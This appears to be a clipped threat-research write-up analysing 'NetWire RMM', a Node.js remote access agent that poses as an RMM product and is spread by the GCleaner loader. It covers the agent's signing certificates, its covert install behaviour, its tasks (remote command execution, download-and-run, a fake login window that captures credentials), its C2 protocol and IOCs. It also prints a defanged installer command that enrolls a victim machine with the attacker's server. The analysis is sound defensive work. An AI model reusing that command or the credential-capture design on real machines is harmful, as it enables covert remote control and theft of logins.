@@ -1,0 +1,206 @@
+---
+title: NetWire RMM
+source: https://research.openanalysis.net/netwire-rmm/rat/rmm/gcleaner/2026/12/30/netwire-rmm.html
+source_host: research.openanalysis.net
+clip_date: 2026-12-31T07:56:24+08:00
+trace_id: e56f324e-7927-40a0-9b0f-5442edb92b36
+content_hash: adbf5c930d277879c43526f98071a3a5e49b1639e221b44ac21187df67ed657b
+status: synced
+tags: []
+series: null
+feed_source: OALabs·恶意软件逆向
+ai_summary: null
+ai_summary_style: null
+images_status:
+  total: 1
+  succeeded: 0
+  failed_urls:
+    - https://i.imgur.com/PnkC9H8.png
+notion_page_id: 44675244-d011-81f3-8e10-c76035990a74
+ioc:
+  cves: []
+  cwes: []
+  hashes:
+    - 056c2b3c7435df281d7722035e646f781f3f8108673c124729887a8893a38795
+    - 0b25ff284a7b2a69eefe78f914404ecc
+    - 12bbb4bd65504d65291af334234b14b92ecad185471a111bedbf11205564267c
+    - 142e0e3745debda81dedfe9800b295f5131f27a8daa84e09158d2f26597bc56c
+    - 1f980e65b3ed4aa5b0c9ce794a20da974052c13a
+    - 217bc4271085d53722def43880542ea1e05ebc937b27bc4a6e421af7fd9b0390
+    - 3da78a78931ef342e840a61dc226f94ebfb5481d9937876cdd3948e42bb46d34
+    - 4fd1a486683c83cbbb8803064c3ff24d8767116003dcc6a1880b7ec8cc39cc7d
+    - 547ef6ce687c02a90d0cb007b47bc642
+    - 577d0758a9f06c8ac63f71d15821842e3de1cf340ff5276cb91abf73bc91b755
+    - 5a83b5f2dcc71065ee4bce1f19d101478b7bffb8af1e2d6c75555659c41b318c
+    - 6147a2dc298ef944fe4df74775657588f16c42cd37baf73eac862e42349fb171
+    - 68c427b1f68546012f3d31d15edbe227e51c2a6e
+    - 6c46e2a90852658e50ee515f60849eefa077884a58414e93c0511f082d263a28
+    - 7ec5f4c2d12af7de05f4402cce23af4b800b9e23
+    - 95ec55eae24b6712fbf52cdd3c803cec5d7b087947574eae218def50f535ffd2
+    - b91a84e3fd12cad45973cf90a58175c9350c1bee486173226d23e2297b1489f2
+    - ce2248a19f4b2eb3094d76837319f59d909e633baa2c09e02cb5bb7e36bd5601
+    - db118ce3feac143f88107ce59461cfbb5b479b03f9e34b16c5aa3f3032380cd6
+  domains:
+    - netwireremote.com
+    - rmm.netwireremote.com
+  tools: []
+  techniques: []
+---
+
+## Overview
+
+NetWire RMM is a remote access agent written in Node.js. It looks like a commercial remote monitoring and management (RMM) product, but we found no vendor, no product documentation and no public reporting on it as of 2026-12-30. It was delivered by the malware loader GCleaner.
+
+### Name
+
+The name is the developer's. It is used in the certificate that signs the files. We found no connection to the NetWire RAT (NetWiredRC), whose suspected operator was arrested in 2023. That one is native code. This one is JavaScript with a small.NET helper.
+
+### Website
+
+The website shows a login page for an "Admin Control Center". It describes NetWire RMM as "a single self-hosted console built for managed service teams". It has no company name, price or sign-up. Accounts are "provisioned by a platform administrator".
+
+![⚠️ 图片托管失败](https://i.imgur.com/PnkC9H8.png)
+
+### Is it a real product?
+
+It is not known who is behind it or how it is offered. These facts speak against a normal RMM product:
+
+-   Two builds were delivered by GCleaner, which installs malware for paying customers.
+-   One of these builds is named `svchost`, after the Windows system process.
+-   The domain `netwireremote[.]com` was registered on 2026-12-10.
+-   The certificate "NetWire RMM" is self-signed. It was created on 2026-12-11.
+-   The two certificates from public certificate authorities are in names that do not match the product. One of them is revoked.
+-   The installer runs without a window. Version 1.6 also hides the program folder and sets `SystemComponent`, so that the program is not in the list of installed apps.
+-   In version 1.6, the installer is deleted after the installation if it is in the Downloads folder.
+-   The agent does not ask the user before a remote session starts.
+
+## Samples
+
+| SHA256 | Component | Version |
+| --- | --- | --- |
+| `b91a84e3fd12cad45973cf90a58175c9350c1bee486173226d23e2297b1489f2` | Installer, Certum certificate | 1.6.1 |
+| `6147a2dc298ef944fe4df74775657588f16c42cd37baf73eac862e42349fb171` | Installer, self-signed | 1.6.1 |
+| `142e0e3745debda81dedfe9800b295f5131f27a8daa84e09158d2f26597bc56c` | Agent, `netwire.exe` | 1.6.1 |
+| `db118ce3feac143f88107ce59461cfbb5b479b03f9e34b16c5aa3f3032380cd6` | Service host | 1.6.1 |
+| `217bc4271085d53722def43880542ea1e05ebc937b27bc4a6e421af7fd9b0390` | Installer, self-signed | 1.6.0 |
+| `577d0758a9f06c8ac63f71d15821842e3de1cf340ff5276cb91abf73bc91b755` | Agent, `svchost.exe` | 1.6.0 |
+| `6c46e2a90852658e50ee515f60849eefa077884a58414e93c0511f082d263a28` | Service host | 1.6.0 |
+| `ce2248a19f4b2eb3094d76837319f59d909e633baa2c09e02cb5bb7e36bd5601` | Installer, SSL.com certificate | 1.3.1 |
+| `056c2b3c7435df281d7722035e646f781f3f8108673c124729887a8893a38795` | Agent, `netwire-agent.exe` | 1.3.1 |
+| `12bbb4bd65504d65291af334234b14b92ecad185471a111bedbf11205564267c` | Service host | 1.3.1 |
+
+The product name is different in each version: "NetWire Agent" in 1.3.1, "svchost" in 1.6.0 and "NetWire" in 1.6.1. The two 1.6.1 installers are the same file with different signatures.
+
+Intelligence from our partners at the [Loader Insight Agency](https://loaderinsight.agency/) (LIA) shows that GCleaner delivered [version 1.6.0](https://loaderinsight.agency/?p=payload_view&hash=217bc4271085d53722def43880542ea1e05ebc937b27bc4a6e421af7fd9b0390) and [version 1.6.1](https://loaderinsight.agency/?p=payload_view&hash=b91a84e3fd12cad45973cf90a58175c9350c1bee486173226d23e2297b1489f2) from the same URL on 2026-12-30.
+
+| Time (UTC) | Event |
+| --- | --- |
+| 2026-12-10 01:09 | Domain registered |
+| 2026-12-11 08:18 | Start date of the self-signed certificate |
+| 2026-12-12 07:15 | Version 1.3.1 signed with an SSL.com certificate |
+| 2026-12-29 17:13 | Version 1.6.0 signed with the self-signed certificate |
+| 2026-12-30 10:30 | Version 1.6.0 delivered by GCleaner |
+| 2026-12-30 13:09 | Version 1.6.1 signed with the self-signed certificate |
+| 2026-12-30 13:21 | Version 1.6.1 signed with a Certum certificate |
+| 2026-12-30 13:23 | Version 1.6.1 delivered by GCleaner |
+
+### Certificates
+
+The signatures are valid for the files: the signed hashes match, and no certificate was copied from another program. The problem is the name on them.
+
+| Certificate | Issued by | Name on the certificate | Result |
+| --- | --- | --- | --- |
+| Self-signed | Itself | "NetWire RMM" | **Fake.** No certificate authority checked the name, and Windows does not trust it |
+| SSL.com | SSL.com, a public certificate authority | "LAST OG TANK AS", Rud, Norway | **Mismatched and revoked.** The files say "NetWire RMM" or "Calculator" |
+| Certum | Certum, a public certificate authority | "Leslie Emmett", Acworth, Georgia, US | **Mismatched.** The files say "NetWire" or "Calculator". Not revoked as of 2026-12-30 |
+
+The revocation of the SSL.com certificate is dated 2026-11-20, before its first day of use, so none of its signatures are valid any more.
+
+Only the certificates connect LAST OG TANK AS and Leslie Emmett to the developer. Their names may have been used without their knowledge. The signing times are from the timestamps in the signatures.
+
+The SSL.com and Certum certificates lead to the same party or the same signing service. Both were also used on a.NET launcher named `Calculator`. One copy was signed with the SSL.com certificate on 2026-12-08 and one with the Certum certificate on 2026-12-28. Another copy with the SSL.com certificate was uploaded to UnpacMe on 2026-12-04. GCleaner delivered the Certum copy on 2026-12-28 from the same URL as NetWire RMM. The launcher only starts `Calculator.dll`, a separate file, so its purpose is not known.
+
+| SHA256 | Certificate |
+| --- | --- |
+| `5a83b5f2dcc71065ee4bce1f19d101478b7bffb8af1e2d6c75555659c41b318c` | SSL.com |
+| `3da78a78931ef342e840a61dc226f94ebfb5481d9937876cdd3948e42bb46d34` | SSL.com |
+| `4fd1a486683c83cbbb8803064c3ff24d8767116003dcc6a1880b7ec8cc39cc7d` | Certum |
+
+The SSL.com certificate is also on a calculator written in Go, `95ec55eae24b6712fbf52cdd3c803cec5d7b087947574eae218def50f535ffd2`. LIA saw GCleaner deliver it from the same URL on 2026-12-11.
+
+## Analysis
+
+### Installer
+
+The installer is made with NSIS. In version 1.6.1, it writes the files to `C:\Program Files\NetWire` and then runs the agent once with the server and an enrollment token:
+
+```
+netwire.exe install --silent --package exe --verify --server "hxxps://rmm.netwireremote[.]com" --token "<prefix>.<secret>"
+```
+
+All builds use the same server. Each version has a different token, and the two 1.6.1 installers share one. The server and the token are not in the agent.
+
+The agent creates a service named `NetWireAgent` that runs as SYSTEM. Only SYSTEM and administrators can access the service or the data folder `C:\ProgramData\NetWire`.
+
+### Agent
+
+The agent is a Node.js program packed with `pkg`. Its JavaScript is minified but not encrypted. It also has code for Linux and macOS, but all known files are for Windows.
+
+These are the tasks in version 1.6.1:
+
+| Task | Action |
+| --- | --- |
+| `command`, `script`, `tool` | Run commands and scripts with cmd, PowerShell or Python |
+| `blob` | Download a file and run it (EXE, MSI, PowerShell or cmd) |
+| `transfer` | Read and write files |
+| `scan` | Send the installed software, services, updates and security settings |
+| `clipboard` | Read or set the clipboard |
+| `prompt` | Show a login window and send the typed username and password to the server |
+| `chat`, `message` | Show a window with a message to the user |
+| `privacy` | Cover all screens with a black window |
+| `power` | Shut down, restart, lock or keep the machine awake |
+| `patch` | Install Windows updates |
+| `reconfigure` | Change the server |
+| `uninstall` | Remove the agent |
+
+The operator can also see the screen and control the mouse and keyboard. This is done with a PowerShell script, `remote-helper.ps1`.
+
+The title and the text of the login window are set by the operator, so it can pose as the login of any program. When the user submits it, the agent reports `captured for <username>`.
+
+### Network
+
+The agent sends the token to `/api/agent/enroll` and gets an ID and a secret. It then keeps a WebSocket connection open to `/ws/agent` and also asks for tasks at `/api/agent/poll` every 6 seconds. HTTP requests have the user agent `NetwireAgent/1.0` and the headers `x-agent-id` and `x-agent-secret`.
+
+### Service host
+
+`NetWireAgentHost.exe` is a.NET program. It runs the agent as a Windows service, encrypts the agent's secret with DPAPI and deletes the installer.
+
+## IOCs
+
+### Network
+
+| Indicator | Description |
+| --- | --- |
+| `rmm.netwireremote[.]com` | Server |
+| `netwireremote[.]com` | Domain of the developer |
+| `NetwireAgent/1.0` | User agent |
+| `hxxp://109.238.86[.]13/service` | Installer download (GCleaner) |
+
+### Host
+
+| Indicator | Description |
+| --- | --- |
+| `C:\Program Files\NetWire\` | Program folder, hidden (1.6.1) |
+| `C:\ProgramData\NetWire\` | Config and logs |
+| `NetWireAgent` | Service |
+| `NetWireAgent-<10 hex characters>` | Temporary scheduled tasks for actions in the user's session |
+| `NetWireAgentUninstall` | Scheduled task for the removal |
+| `HKLM\Software\Microsoft\Windows\CurrentVersion\Uninstall\NetWire` | Holds the server in `EnrollServer` (1.6) |
+
+### Certificates
+
+| SHA1 thumbprint | Description |
+| --- | --- |
+| `68c427b1f68546012f3d31d15edbe227e51c2a6e` | Self-signed (fake), "NetWire RMM" |
+| `1f980e65b3ed4aa5b0c9ce794a20da974052c13a` | Certum, "Leslie Emmett", name does not match the program, serial `0b25ff284a7b2a69eefe78f914404ecc` |
+| `7ec5f4c2d12af7de05f4402cce23af4b800b9e23` | SSL.com, "LAST OG TANK AS", name does not match the program, revoked, serial `547ef6ce687c02a90d0cb007b47bc642` |
